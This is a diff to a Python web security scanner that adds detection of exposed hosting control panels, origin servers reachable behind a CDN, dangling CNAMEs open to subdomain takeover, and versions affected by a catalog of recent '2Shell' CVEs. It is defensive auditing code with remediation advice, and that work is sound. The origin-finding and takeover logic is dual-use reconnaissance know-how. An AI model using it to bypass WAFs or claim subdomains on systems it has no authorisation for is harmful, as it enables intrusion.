-                "severity": panel["severity"]}
+        ver = _panel_version(r, name)
+        return {"panel": name, "host": host, "port": port,
+                "path": path if not port else "/",
+                "url": getattr(r, "url", ""), "status": r.status_code, "size": size,
+                "signals": hits, "version": ver, "kev": _panel_kev(name, ver)}
 
+    found = []
     if jobs:
         with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
-            for res in ex.map(probe, jobs):
-                if not res:
-                    continue
-                prev = seen.get(res["panel"])
-                # keep the strongest evidence per panel
-                if not prev or len(res["signals"]) > len(prev["signals"]):
-                    seen[res["panel"]] = res
+            found = [x for x in ex.map(probe, jobs) if x]
 
-    result["panels"] = sorted(seen.values(), key=lambda x: x["panel"])
+    # One panel per (host, port): Webmin and Virtualmin share 10000, Hestia and
+    # Vesta share 8083. The answer with the most signals wins; a tie goes to the
+    # more specific product (the one whose own title matched).
+    best = {}
+    for f in found:
+        k = (f["host"], f["port"] or f["path"])
+        cur = best.get(k)
+        if not cur or len(f["signals"]) > len(cur["signals"]) or (
+                len(f["signals"]) == len(cur["signals"]) and f["panel"] in ("Virtualmin", "Hestia")):
+            best[k] = f
+    # then one entry per panel product, strongest evidence kept
+    per_panel = {}
+    for f in best.values():
+        cur = per_panel.get(f["panel"])
+        if not cur or len(f["signals"]) > len(cur["signals"]):
+            per_panel[f["panel"]] = f
+
+    result["panels"] = sorted(per_panel.values(), key=lambda x: x["panel"])
     for p in result["panels"]:
-        where = f"port {p['port']}" if p["port"] else f"path {p['path']}"
-        result["findings"].append({
+        where = (f"port {p['port']}" if p["port"] else
+                 (f"{p['host']}" if p["host"] != domain else f"path {p['path']}"))
+        sev = "high" if p["kev"] else "medium"
+        p["severity"] = sev
+        detail = (f"{p['panel']}" + (f" {p['version']}" if p["version"] else "")
+                  + f" reachable on {where}. A control panel administers the whole hosting "
+                    f"account; restrict it by IP or put it behind a VPN.")
+        for k in p["kev"]:
+            detail += f" Version is affected by {k['cve']} ({k['why']}; CISA KEV)."
+        f = {
             "name": f"{p['panel']} control panel exposed",
-            "severity": p["severity"],
-            "detail": (f"{p['panel']}"
-                       + (f" {p['version']}" if p["version"] else "")
-                       + f" reachable on {where}. A control panel administers the "
-                         f"whole hosting account; restrict it by IP or put it "
-                         f"behind a VPN rather than exposing it publicly."),
-            "url": p["url"], "port": p["port"], "path": p["path"],
-            # what the panel actually answered, so the finding can be judged
-            # rather than taken on trust: a 401 is a panel that is there and
-            # asking for credentials, a 200 is one that is not
+            "severity": sev, "detail": detail,
+            "url": p["url"], "port": p["port"], "path": p["path"], "host": p["host"],
             "status": p.get("status"), "size": p.get("size"),
             "evidence": ", ".join(p["signals"]),
             "confidence": "confirmed",
-        })
+        }
+        if p["kev"]:
+            f["cve"] = p["kev"][0]["cve"]
+        result["findings"].append(f)
 
-    # An open panel port with no matching login interface is reported as a port,
-    # not as a panel: something answers there, but nothing proves what.
+    for sh in result["service_hosts"]:
+        if sh["origin_exposed"]:
+            result["findings"].append({
+                "name": f"{sh['host']} bypasses the CDN",
+                "severity": "low", "url": f"https://{sh['host']}/",
+                "detail": (f"{domain} is behind {cdn}, but {sh['host']} resolves to {sh['ip']}, "
+                           f"outside the CDN. That address is likely the origin server."),
+                "confidence": "confirmed",
+            })
+
     matched_ports = {p["port"] for p in result["panels"] if p["port"]}
-    unexplained = [p for p in result["ports_open"] if p not in matched_ports]
+    unexplained = [p for p in result["ports_open"]
+                   if p not in matched_ports and p not in edge_ports]
     if unexplained:
         result["notes"].append(
             "Open on a known panel port with no panel interface recognised: "
@@ -12132,6 +14401,1418 @@ def scan_control_panels(domain):
     result["total_found"] = len(result["panels"])
     return result
 
+
+# ═══════════════════════════════════════════════════════════════
+# MODULE: ORIGIN IP FINDER
+# ═══════════════════════════════════════════════════════════════
+# A CDN or WAF in front of a site only protects it while nobody can reach the
+# origin directly. This module gathers candidate addresses from records the
+# owner published themselves (MX, SPF, subdomains outside the CDN, common
+# origin hostnames) and confirms a candidate by asking it for the site with
+# the right Host header and comparing the answer to the real homepage.
+
+_ORIGIN_HOSTS = ("origin", "direct", "direct-connect", "origin-www", "www-origin", "backend",
+                 "cpanel", "webmail", "mail", "ftp", "dev", "staging", "old", "server", "host")
+
+
+def _is_public_ipv4(ip):
+    try:
+        a = ipaddress.ip_address(ip)
+        return a.version == 4 and not (a.is_private or a.is_loopback or a.is_reserved
+                                       or a.is_link_local or a.is_multicast)
+    except Exception:
+        return False
+
+
+def _origin_candidates(domain):
+    """{ip: [where it came from, ...]} for addresses outside the CDN."""
+    cands = {}
+
+    def add(ip, why):
+        if _is_public_ipv4(ip) and not _cdn_identity(ip):
+            cands.setdefault(ip, [])
+            if why not in cands[ip]:
+                cands[ip].append(why)
+
+    # MX hosts: mail is very often on the same box as the site
+    for a in dns_query(domain, "MX") or []:
+        host = (a.get("data") or "").split()[-1].rstrip(".")
+        for ip in _host_ips(host):
+            add(ip, f"MX {host}")
+
+    # SPF: ip4 ranges (single addresses only) and a/mx mechanisms
+    for txt in _txt_values(dns_query(domain, "TXT") or []):
+        if not txt.lower().startswith("v=spf1"):
+            continue
+        for tok in txt.split():
+            t = tok.lower().lstrip("+")
+            if t.startswith("ip4:"):
+                val = t[4:]
+                if "/" not in val or val.endswith("/32"):
+                    add(val.split("/")[0], "SPF ip4")
+            elif t == "a" or t.startswith("a:"):
+                h = t[2:] if t.startswith("a:") else domain
+                for ip in _host_ips(h):
+                    add(ip, f"SPF a ({h})")
+
+    # common origin / service hostnames
+    def look(sub):
+        host = f"{sub}.{domain}"
+        return host, _host_ips(host)
+    with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
+        for host, ips in ex.map(look, _ORIGIN_HOSTS):
+            for ip in ips:
+                add(ip, host)
+
+    # subdomains already enumerated in this scan (shared, not re-queried)
+    try:
+        inv = _ONCE.get(("subdomains", domain.lower()))
+        rows = (inv["val"] or {}).get("resolved", []) if inv and inv["ev"].is_set() else []
+        for row in rows:
+            for ip in row.get("ips") or ([row["ip"]] if row.get("ip") not in (None, "-") else []):
+                add(ip, row["subdomain"])
+    except Exception:
+        pass
+    return cands
+
+
+def _origin_verify(ip, domain, ref_title, ref_body):
+    """Does this IP serve the site? Returns (verdict, detail)."""
+    for scheme in ("https", "http"):
+        try:
+            r = requests.get(f"{scheme}://{ip}/", headers={"Host": domain, "User-Agent": DEFAULT_UA},
+                             timeout=6, verify=False, allow_redirects=False)
+        except Exception:
+            continue
+        h = {k.lower(): str(v).lower() for k, v in r.headers.items()}
+        if ("cf-ray" in h or h.get("server") == "cloudflare" or "x-amz-cf-id" in h
+                or "x-sucuri-id" in h or "akamai" in h.get("server", "")
+                or "x-akamai-transformed" in h or "fastly" in h.get("x-served-by", "")
+                or "cloudfront" in h.get("via", "")):
+            return "edge", "answers through a CDN edge, not the origin"
+        loc = r.headers.get("Location", "")
+        if r.status_code in (301, 302, 307, 308) and domain in loc:
+            return "likely", f"{scheme.upper()} redirects to {loc[:80]} for Host {domain}"
+        t = _page_title(r)
+        body = (r.text or "")[:3000]
+        if ref_title and t and t.strip().lower() == ref_title.strip().lower():
+            return "confirmed", f"{scheme.upper()} answers Host {domain} with the same page title \"{t[:60]}\""
+        if ref_body and body and _similar(body, ref_body) >= 0.85:
+            return "confirmed", f"{scheme.upper()} answers Host {domain} with the same homepage"
+        return "no", f"{scheme.upper()} {r.status_code}, different content"
+    return "no", "no HTTP answer"
+
+
+def scan_origin(domain):
+    """Find the origin server behind a CDN or WAF."""
+    if not HAS_REQUESTS:
+        return {"error": "requests required"}
+    ips = resolve(domain) or {}
+    front = (ips.get("v4") or [None])[0]
+    if not front:
+        return {"error": "cannot resolve domain"}
+    cdn = _cdn_identity(front, domain)
+    result = {"domain": domain, "front_ip": front, "cdn": cdn, "candidates": [],
+              "origins": [], "findings": []}
+    if not cdn:
+        result["note"] = f"{domain} does not resolve to a known CDN edge; {front} is likely the origin itself."
+        return result
+
+    ref_title, ref_body = "", ""
+    try:
+        h = requests.get(f"https://{domain}/", timeout=8, verify=False,
+                         headers={"User-Agent": DEFAULT_UA})
+        ref_title, ref_body = _page_title(h), (h.text or "")[:3000]
+    except Exception:
+        pass
+
+    cands = _origin_candidates(domain)
+    order = sorted(cands, key=lambda ip: -len(cands[ip]))[:25]
+
+    def chk(ip):
+        v, d = _origin_verify(ip, domain, ref_title, ref_body)
+        return {"ip": ip, "sources": cands[ip], "verdict": v, "detail": d}
+    with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+        result["candidates"] = list(ex.map(chk, order))
+    result["origins"] = [c for c in result["candidates"] if c["verdict"] in ("confirmed", "likely")]
+    for c in result["origins"]:
+        result["findings"].append({
+            "name": f"Origin server reachable directly: {c['ip']}",
+            "severity": "medium" if c["verdict"] == "confirmed" else "low",
+            "url": f"https://{c['ip']}/",
+            "detail": (f"{domain} sits behind {cdn}, but {c['ip']} ({', '.join(c['sources'][:3])}) "
+                       f"serves it too: {c['detail']}. Traffic sent there skips the CDN and its WAF. "
+                       f"Allow only the CDN's addresses at the origin firewall."),
+            "confidence": "confirmed" if c["verdict"] == "confirmed" else "needs-review",
+        })
+    result["severity_counts"] = {}
+    for f in result["findings"]:
+        result["severity_counts"][f["severity"]] = result["severity_counts"].get(f["severity"], 0) + 1
+    result["total_found"] = len(result["origins"])
+    return result
+
+
+# ═══════════════════════════════════════════════════════════════
+# MODULE: SUBDOMAIN TAKEOVER
+# ═══════════════════════════════════════════════════════════════
+# A subdomain whose CNAME still points at a third-party service after the
+# account or resource behind it was deleted can be claimed by anyone who
+# registers that resource. Fingerprints come from the community list
+# can-i-take-over-xyz (data/takeover_fingerprints.json, refresh with
+# `kumo.py --update-takeover`). Kumo adds a CNAME map for the services that
+# list no CNAME, because a body fingerprint alone ("404 Not Found") would match
+# half the web.
+#
+# Verdicts, strongest first:
+#   vulnerable   service marked Vulnerable, CNAME matches, and its unclaimed
+#                fingerprint (or NXDOMAIN, for NXDOMAIN-type services) is seen
+#   unregistered the CNAME target's registrable domain does not exist at all:
+#                anyone can buy it and serve content on the subdomain
+#   dangling     CNAME points somewhere that returns NXDOMAIN, service unknown
+#   edge case    service marked Edge case and its fingerprint is seen: depends
+#                on account settings, needs a manual check
+#
+# Detection only: nothing is ever registered or claimed.
+
+_TAKEOVER_EXTRA_CNAMES = {
+    "Github": ["github.io", "github.map.fastly.net"],
+    "Heroku": ["herokuapp.com", "herokudns.com", "herokussl.com"],
+    "Shopify": ["myshopify.com", "shops.myshopify.com"],
+    "Netlify": ["netlify.app", "netlify.com"],
+    "Tumblr": ["domains.tumblr.com"],
+    "Webflow": ["proxy.webflow.com", "proxy-ssl.webflow.com"],
+    "Wix": ["wixdns.net"],
+    "Pantheon": ["pantheonsite.io"],
+    "Readthedocs": ["readthedocs.io"],
+    "Canny": ["canny.io"],
+    "Cargo Collective": ["cargocollective.com"],
+    "Intercom": ["custom.intercom.help"],
+    "Tilda": ["tilda.ws"],
+    "Pingdom": ["stats.pingdom.com"],
+    "Campaign Monitor": ["createsend.com"],
+    "Getresponse": ["gr8.com"],
+    "Frontify": ["frontify.com"],
+    "Landingi": ["landingi.com"],
+    "Vercel": ["vercel-dns.com", "vercel.app"],
+    "Smugsmug": ["domains.smugmug.com"],
+    "Short.io": ["short.io"],
+    "Smartling": ["smartling.com"],
+    "Mashery": ["mashery.com"],
+}
+
+_TAKEOVER_DB = None
+
+
+def _takeover_db():
+    """Fingerprint list, loaded once: can-i-take-over-xyz + Kumo's CNAME map."""
+    global _TAKEOVER_DB
+    if _TAKEOVER_DB is not None:
+        return _TAKEOVER_DB
+    path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "data",
+                        "takeover_fingerprints.json")
+    try:
+        with open(path, encoding="utf-8") as fh:
+            raw = json.load(fh)
+    except Exception:
+        raw = []
+    db = []
+    for e in raw:
+        status = (e.get("status") or "").lower()
+        if status == "not vulnerable":
+            continue
+        cnames = [c.lower().strip(".") for c in (e.get("cname") or [])
+                  if c and not re.match(r'^\d+\.\d+\.\d+\.\d+$', c) and "://" not in c]
+        cnames += _TAKEOVER_EXTRA_CNAMES.get(e.get("service"), [])
+        if not cnames:
+            continue            # no CNAME to anchor on: a body string alone is too weak
+        db.append({
+            "service": e.get("service"),
+            "status": "vulnerable" if e.get("vulnerable") else "edge case",
+            "cnames": sorted(set(cnames)),
+            "fingerprint": e.get("fingerprint") or "",
+            "nxdomain": bool(e.get("nxdomain")),
+            "discussion": e.get("discussion") or "",
+        })
+    _TAKEOVER_DB = db
+    return db
+
+
+def _takeover_service(cname):
+    """The service entry whose CNAME suffix matches, or None."""
+    c = (cname or "").lower().strip(".")
+    for e in _takeover_db():
+        for suf in e["cnames"]:
+            if c == suf or c.endswith("." + suf):
+                return e
+    return None
+
+
+def _takeover_fetch(host):
+    """Fetch a subdomain's root over https then http (overridable in tests)."""
+    if not HAS_REQUESTS:
+        return None
+    for scheme in ("https", "http"):
+        try:
+            return requests.get(f"{scheme}://{host}/", timeout=8, verify=False,
+                                allow_redirects=True,
+                                headers={"User-Agent": DEFAULT_UA, "Accept": "*/*"})
+        except Exception:
+            continue
+    return None
+
+
+def _fingerprint_seen(resp, fp):
+    """Does a response show the service's unclaimed fingerprint?"""
+    if resp is None or not fp:
+        return False
+    m = re.match(r'^HTTP_STATUS=(\d{3})$', fp.strip())
+    if m:
+        return resp.status_code == int(m.group(1))
+    body = ""
+    try:
+        body = resp.text or ""
+    except Exception:
+        pass
+    # the list writes a few as regex ("Tunnel .*.ngrok.io not found"), some
+    # with markdown backticks between alternative strings
+    for part in [p.strip() for p in fp.split("` `")]:
+        part = part.strip("`")
+        if not part:
+            continue
+        try:
+            if re.search(part, body, re.I):
+                return True
+        except re.error:
+            if part.lower() in body.lower():
+                return True
+    return False
+
+
+def _registrable_missing(host):
+    """True if the registrable domain of host does not exist (NXDOMAIN on SOA)."""
+    reg = _registrable(host)
+    if not reg or "." not in reg:
+        return False
+    _, st = dns_query_ex(reg, "SOA")
+    return st == "nxdomain"
+
+
+def _takeover_check(name):
+    """Assess one name. Returns a finding dict or None."""
+    ch = _dns_chain(name)
+    if not ch["cnames"]:
+        return None
+    target = ch["cnames"][-1]
+    svc = _takeover_service(target) or next(
+        (_takeover_service(c) for c in ch["cnames"] if _takeover_service(c)), None)
+
+    base = {"subdomain": name, "cname": target, "cname_chain": ch["cnames"],
+            "dns_status": ch["status"]}
+
+    if svc:
+        if svc["nxdomain"]:
+            if ch["status"] == "nxdomain":
+                return {**base, "service": svc["service"], "verdict": svc["status"],
+                        "severity": "high" if svc["status"] == "vulnerable" else "medium",
+                        "evidence": f"CNAME to {target} ({svc['service']}) returns NXDOMAIN"}
+            return None
+        if ch["status"] == "nxdomain":
+            # the service hostname itself is gone: the resource was deleted
+            return {**base, "service": svc["service"], "verdict": svc["status"],
+                    "severity": "high" if svc["status"] == "vulnerable" else "medium",
+                    "evidence": f"CNAME to {target} ({svc['service']}) no longer resolves"}
+        resp = _takeover_fetch(name)
+        if _fingerprint_seen(resp, svc["fingerprint"]):
+            return {**base, "service": svc["service"], "verdict": svc["status"],
+                    "severity": "high" if svc["status"] == "vulnerable" else "low",
+                    "http_status": getattr(resp, "status_code", None),
+                    "evidence": f"{svc['service']} unclaimed-resource page: "
+                                f"\"{svc['fingerprint'][:80]}\""}
+        return None
+
+    if ch["status"] == "nxdomain":
+        if _registrable_missing(target):
+            return {**base, "service": None, "verdict": "unregistered", "severity": "high",
+                    "evidence": f"CNAME target domain {_registrable(target)} is not registered"}
+        return {**base, "service": None, "verdict": "dangling", "severity": "medium",
+                "evidence": f"CNAME to {target} returns NXDOMAIN"}
+    return None
+
+
+def _ns_takeover(domain):
+    """Nameservers of the domain whose own registrable domain does not exist."""
+    out = []
+    ans, st = dns_query_ex(domain, "NS")
+    if st != "ok":
+        return out
+    seen = set()
+    for a in ans or []:
+        if a.get("type") != 2:
+            continue
+        ns = (a.get("data") or "").rstrip(".").lower()
+        reg = _registrable(ns)
+        if not ns or reg in seen:
+            continue
+        seen.add(reg)
+        if _registrable_missing(ns):
+            out.append({"subdomain": domain, "cname": ns, "cname_chain": [ns],
+                        "service": None, "verdict": "unregistered", "severity": "critical",
+                        "evidence": f"nameserver {ns} sits on {reg}, which is not registered: "
+                                    f"whoever buys it controls the zone"})
+    return out
+
+
+def scan_takeover(domain):
+    """Subdomain takeover: dangling CNAMEs, unclaimed services, unregistered NS domains."""
+    inv = scan_subdomains(domain) or {}
+    names = sorted(set([domain, f"www.{domain}"] + list(inv.get("subdomains") or [])))
+    cap = _env_int("KUMO_TAKEOVER_MAX", 400, 0)
+    names = names[:cap]
+    results = []
+    with concurrent.futures.ThreadPoolExecutor(max_workers=20) as ex:
+        for res in ex.map(lambda n: _safe(_takeover_check, n), names):
+            if res:
+                results.append(res)
+    results.extend(_ns_takeover(domain))
+    order = {"vulnerable": 0, "unregistered": 1, "dangling": 2, "edge case": 3}
+    results.sort(key=lambda r: (order.get(r["verdict"], 9), r["subdomain"]))
+    findings = []
+    for r in results:
+        label = {"vulnerable": "Subdomain takeover", "unregistered": "Unregistered CNAME/NS target",
+                 "dangling": "Dangling CNAME", "edge case": "Possible takeover (edge case)"}[r["verdict"]]
+        findings.append({
+            "name": f"{label}: {r['subdomain']}" + (f" ({r['service']})" if r.get("service") else ""),
+            "severity": r["severity"], "url": f"http://{r['subdomain']}/",
+            "detail": r["evidence"] + (". Needs a manual check: depends on the service's account settings."
+                                       if r["verdict"] == "edge case" else "."),
+            "confidence": "confirmed" if r["verdict"] in ("vulnerable", "unregistered") else "needs-review",
+        })
+    counts = {}
+    for f in findings:
+        counts[f["severity"]] = counts.get(f["severity"], 0) + 1
+    return {"checked": len(names), "results": results, "findings": findings,
+            "severity_counts": counts, "total_found": len(results),
+            "fingerprints": len(_takeover_db()),
+            "source": "can-i-take-over-xyz + Kumo CNAME map"}
+
+
+def _safe(fn, *a):
+    try:
+        return fn(*a)
+    except Exception:
+        return None
+
+
+# ═══════════════════════════════════════════════════════════════
+# MODULE: LIVE SURFACE SWEEP
+# ═══════════════════════════════════════════════════════════════
+# The subdomain module finds names; this one scans the live ones. Forgotten
+# dev, staging and admin hosts are where most real findings sit, while the
+# deep modules otherwise only ever look at the apex domain.
+
+_SURFACE_HINTS = ("admin", "dev", "staging", "stg", "test", "uat", "qa", "beta", "old",
+                  "legacy", "internal", "api", "portal", "jenkins", "gitlab", "grafana",
+                  "kibana", "vpn", "sso", "auth", "backup", "preprod", "demo", "cpanel")
+
+
+def _surface_rank(row):
+    h = row.get("http") or {}
+    name = row["subdomain"].split(".")[0]
+    score = 0
+    if any(k in name for k in _SURFACE_HINTS):
+        score += 5
+    if h.get("status") in (200, 401, 403):
+        score += 2
+    t = (h.get("title") or "").lower()
+    if any(k in t for k in ("login", "sign in", "admin", "dashboard", "index of", "welcome to")):
+        score += 3
+    if h.get("platforms"):
+        score += 1
+    return -score, row["subdomain"]
+
+
+def scan_surface(domain):
+    """Run the high-signal checks on the most interesting live subdomains."""
+    inv = scan_subdomains(domain) or {}
+    live = [r for r in (inv.get("resolved") or [])
+            if r.get("alive") and (r.get("http") or {}).get("status")]
+    cap = _env_int("KUMO_SURFACE_MAX", 12, 0)
+    picked = sorted(live, key=_surface_rank)[:cap]
+
+    def sweep(row):
+        host = row["subdomain"]
+        out = {"host": host, "http": row.get("http"), "findings": [], "cms": None}
+        try:
+            sigs = _catchall_baseline(host)
+            home = None
+            try:
+                home = requests.get(f"{(row.get('http') or {}).get('scheme') or 'https'}://{host}/",
+                                    timeout=6, verify=False, headers={"User-Agent": DEFAULT_UA})
+            except Exception:
+                pass
+            brand = _site_brand(host, home)
+            for f in _run_vuln_rules(host, sigs, brand=brand, severities=("critical", "high"),
+                                     rules=_all_vuln_rules() + _two_shell_rules()):
+                out["findings"].append(f)
+        except Exception:
+            pass
+        try:
+            c = scan_cms(host)
+            if c.get("cms"):
+                out["cms"] = f"{c.get('cms_name')} {c.get('version') or ''}".strip()
+                out["findings"] += [f for f in c.get("findings", [])
+                                    if f.get("severity") in ("critical", "high", "medium")]
+        except Exception:
+            pass
+        return out
+
+    hosts = []
+    if picked:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=4) as ex:
+            hosts = list(ex.map(sweep, picked))
+    findings = []
+    for h in hosts:
+        for f in h["findings"]:
+            g = dict(f)
+            g["host"] = h["host"]
+            g["name"] = f"[{h['host']}] {f.get('name')}"
+            findings.append(g)
+    counts = {}
+    for f in findings:
+        counts[f["severity"]] = counts.get(f["severity"], 0) + 1
+    return {"live_total": len(live), "swept": len(hosts), "cap": cap,
+            "hosts": hosts, "findings": findings, "severity_counts": counts,
+            "total_found": len(findings),
+            "note": ("No live subdomains to sweep." if not live else
+                     f"Swept {len(hosts)} of {len(live)} live subdomains, most interesting first "
+                     f"(set KUMO_SURFACE_MAX to change).")}
+
+
+
+# ═══════════════════════════════════════════════════════════════
+# 2SHELL MODULE: the "2Shell" family of 2025 and 2026
+# ═══════════════════════════════════════════════════════════════
+#
+# React2Shell (December 2025) started the naming wave and 2026 brought about
+# twenty more. This module is the one place Kumo checks them. Each entry is
+# tested the strongest way the outside allows, and says which way it was:
+#
+#   probe        one benign request whose answer differs between vulnerable
+#                and patched builds (React2Shell). Nothing is executed.
+#   version      a version the server states about itself (a header, a meta
+#                tag, an unauthenticated API), compared with the fixed release.
+#                Distributions that backport fixes keep the old number, so
+#                these findings say "confirm the package version".
+#   fingerprint  only the product or runtime can be seen, not its version.
+#                Reported as "verify", never as vulnerable.
+#   not remote   needs local or physical access (USB2Shell) or an industrial
+#                protocol (PLC2Shell). Listed so the coverage table is honest.
+#
+# Every check was run against a lab before it was added (kumo-tests/t_2shell*).
+
+TWO_SHELL_CATALOG = [
+    # id, name, CVEs, product, disclosed, CISA KEV date (None if not listed), how Kumo checks it
+    ("plc2shell", "PLC2Shell", ["CVE-2026-127148"], "CODESYS Control runtime",
+     "2026-12-02", None, "not remote"),
+    ("vbulletin2shell", "vBulletin2Shell", ["CVE-2026-137330"], "vBulletin",
+     "2026-12-01", None, "version"),
+    ("usb2shell", "USB2Shell", ["CVE-2026-98232"], "Linux kernel (USB storage)",
+     "2026-11-30", None, "not remote"),
+    ("4http2shell", "4HTTP2Shell", ["GHSA-5x85-g4vc-gq53"], "Cacti",
+     "2026-11-26", None, "version + guest check"),
+    ("upload2shell", "Upload2Shell", ["CVE-2026-125396", "CVE-2026-65640"], "Ghostscript; WordPress core",
+     "2026-11-21", None, "version (WordPress part)"),
+    ("ruby2shell", "Ruby2Shell", ["CVE-2026-132825"], "Ruby (and GitLab, Mastodon, Discourse)",
+     "2026-11-18", None, "version + fingerprint"),
+    ("nginx2shell", "NGINX2Shell", ["CVE-2026-123007", "CVE-2026-123633", "CVE-2026-123634",
+                                    "CVE-2026-121810", "CVE-2026-113425"], "nginx / OpenResty",
+     "2026-11-18", None, "version + HTTP/2 check"),
+    ("java2shell", "Java2Shell", ["CVE-2026-114938"], "OpenJDK (AVX-512 VBMI CPUs)",
+     "2026-11-17", None, "fingerprint"),
+    ("4everable2shell", "4EverAble2Shell", ["CVE-2026-90436"], "N-able N-central (Legacy API)",
+     "2026-11-12", "2026-11-18", "version + Legacy API check"),
+    ("able2shell", "Able2Shell", ["CVE-2026-125883", "CVE-2026-125881", "CVE-2026-125878",
+                                  "CVE-2026-125879", "CVE-2026-125882", "CVE-2026-125880",
+                                  "CVE-2026-91000"], "N-able N-central",
+     "2026-11-09", None, "version"),
+    ("node2shell", "Node2Shell / HTTP2Shell", ["CVE-2026-111497"],
+     "Brotli in Node.js, Bun, .NET, Envoy, Istio", "2026-10-21", "2026-10-27", "fingerprint"),
+    ("php2shell", "PHP2Shell", ["CVE-2026-109618", "CVE-2026-109619"], "PHP",
+     "2026-10-20", "2026-10-26", "version"),
+    ("plex2shell", "Plex2Shell", ["CVE-2026-96652", "CVE-2026-96654", "CVE-2026-96655",
+                                  "CVE-2026-96656"], "Plex Media Server",
+     "2026-10-16", "2026-10-20", "version"),
+    ("comment2shell", "Comment2Shell", ["CVE-2026-93485"], "WordPress core",
+     "2026-09-21", None, "version"),
+    ("click2shell", "Click2Shell", ["GHSA-5qf7-2r5p-ppj8"], "WordPress core + theme",
+     "2026-09-18", None, "version"),
+    ("xss2shell", "XSS2Shell", ["CVE-2026-64638"], "WordPress core",
+     "2026-08-06", None, "version"),
+    ("kindarails2shell", "KindaRails2Shell", ["CVE-2026-66066"], "Rails Active Storage",
+     "2026-07-29", None, "fingerprint"),
+    ("wp2shell", "WP2Shell", ["CVE-2026-63030", "CVE-2026-60137"], "WordPress core",
+     "2026-07-17", "2026-07-21", "version"),
+    ("react2shell", "React2Shell", ["CVE-2025-55182"], "React Server Components / Next.js",
+     "2025-12-03", "2025-12-05", "probe"),
+    ("toolshell", "ToolShell", ["CVE-2025-53770", "CVE-2025-53771"], "SharePoint Server (on-prem)",
+     "2025-07-19", "2025-07-20", "version"),
+]
+
+# The four rule-engine checks that belong to this family. They used to run
+# inside the vulnerability scanner; they now run here, once, so the same flaw
+# is not counted twice. The surface sweep still adds them for subdomains.
+_TWO_SHELL_RULE_IDS = {"react2shell-rsc-flight", "nginx2root-http2", "vbulletin2shell-old",
+                       "vbulletin2shell-patchlevel", "php2shell-unpatched-php"}
+
+
+def _two_shell_rules():
+    return [r for r in (VULN_RULES + VULN_RULES_URL_ONLY) if r["id"] in _TWO_SHELL_RULE_IDS]
+
+
+def _v4(v):
+    """'1.43.3.10861-e5521bd8c' -> (1, 43, 3, 10861). Four numeric parts, padded."""
+    m = re.match(r'\s*v?(\d+)(?:\.(\d+))?(?:\.(\d+))?(?:\.(\d+))?', str(v or ""))
+    if not m:
+        return None
+    return tuple(int(g) if g else 0 for g in m.groups())
+
+
+def _v4lt(a, b):
+    ta, tb = _v4(a), _v4(b)
+    return ta is not None and tb is not None and ta < tb
+
+
+def _2s_get(domain, path, timeout=8, allow_redirects=True, port=None, scheme=None, headers=None):
+    """GET over https then http (or one given scheme), optionally on a port."""
+    if not HAS_REQUESTS:
+        return None
+    host = f"{domain.split(':')[0]}:{port}" if port else domain
+    h = dict(_CMS_UA)
+    if headers:
+        h.update(headers)
+    for sch in ([scheme] if scheme else ["https", "http"]):
+        try:
+            return requests.get(f"{sch}://{host}{path}", headers=h, timeout=timeout,
+                                verify=False, allow_redirects=allow_redirects)
+        except Exception:
+            continue
+    return None
+
+
+def _2s_text(r, limit=300000):
+    if r is None:
+        return ""
+    try:
+        return (r.text or "")[:limit]
+    except Exception:
+        return ""
+
+
+def _2shell_fingerprint(home):
+    """
+    What the homepage says about the stack, without extra requests.
+
+    Returns {key: evidence}. Only strong, specific signals are used: a header
+    a product sets, a cookie name it owns, a path it serves assets from.
+    """
+    fp = {}
+    if home is None:
+        return fp
+    H = {k.lower(): str(v) for k, v in home.headers.items()}
+    for prev in getattr(home, "history", []) or []:
+        for k, v in prev.headers.items():
+            H.setdefault(k.lower(), str(v))
+    server, powered = H.get("server", ""), H.get("x-powered-by", "")
+    cookies = H.get("set-cookie", "")
+    body = _2s_text(home)
+
+    m = re.search(r'\bnginx/(\d+\.\d+\.\d+)', server, re.I)
+    if m:
+        fp["nginx"] = m.group(1)
+    m = re.search(r'\bopenresty/(\d+(?:\.\d+){1,3})', server, re.I)
+    if m:
+        fp["openresty"] = m.group(1)
+    m = re.search(r'PHP/(\d+\.\d+(?:\.\d+)?)', f"{powered} {server}")
+    if m:
+        fp["php"] = m.group(1)
+
+    # Microsoft stack
+    m = re.search(r'Microsoft-IIS/(\d+\.\d+)', server)
+    if m:
+        fp["iis"] = m.group(1)
+    if "microsoft-httpapi" in server.lower():
+        fp["httpapi"] = server
+    classic = []
+    if H.get("x-aspnet-version"):
+        classic.append(f"X-AspNet-Version: {H['x-aspnet-version']}")
+        fp["clr"] = H["x-aspnet-version"]
+    if H.get("x-aspnetmvc-version"):
+        classic.append(f"X-AspNetMvc-Version: {H['x-aspnetmvc-version']}")
+    if re.search(r'ASP\.NET_SessionId=', cookies, re.I):
+        classic.append("ASP.NET_SessionId cookie")
+    if re.search(r'\.ASPXAUTH|\.ASPXFORMSAUTH|\.ASPXANONYMOUS', cookies, re.I):
+        classic.append("forms-auth cookie")
+    if re.search(r'name=["\']__VIEWSTATE["\']', body):
+        classic.append("__VIEWSTATE (Web Forms)")
+    if re.search(r'(?:Web|Script)Resource\.axd\?', body):
+        classic.append("WebResource.axd / ScriptResource.axd")
+    if re.search(r'(?:href|action|src)=["\'][^"\']*\.(?:aspx|asmx|ashx)(?:[?"\'#])', body, re.I):
+        classic.append(".aspx / .asmx / .ashx links")
+    if classic:
+        fp["aspnet_classic"] = classic
+    if "kestrel" in server.lower() or re.search(r'\.AspNetCore\.', cookies):
+        fp["aspnet_core"] = server or ".AspNetCore cookie"
+    if "asp.net" in powered.lower():
+        fp["powered_aspnet"] = powered
+    sp = H.get("microsoftsharepointteamservices")
+    if sp:
+        fp["sharepoint"] = sp
+    elif H.get("sprequestguid") or re.search(r'/_layouts/1[56]/', body):
+        fp["sharepoint_hint"] = True
+
+    # JavaScript runtimes and proxies that bundle Brotli (Node2Shell)
+    node = []
+    if re.search(r'\b(Express|Next\.js|Nuxt|Sails|Koa|Hono|Fastify)\b', powered):
+        node.append(f"X-Powered-By: {powered}")
+    if any(k.startswith("x-nextjs") for k in H) or "/_next/static/" in body:
+        node.append("Next.js")
+        fp["next"] = True
+    if "window.__NUXT__" in body or "/_nuxt/" in body:
+        node.append("Nuxt")
+    if re.search(r'^\s*bun\b', server, re.I):
+        node.append(f"Server: {server}")
+    if node:
+        fp["node"] = node
+    if re.search(r'\b(istio-)?envoy\b', server, re.I) or "x-envoy-upstream-service-time" in H:
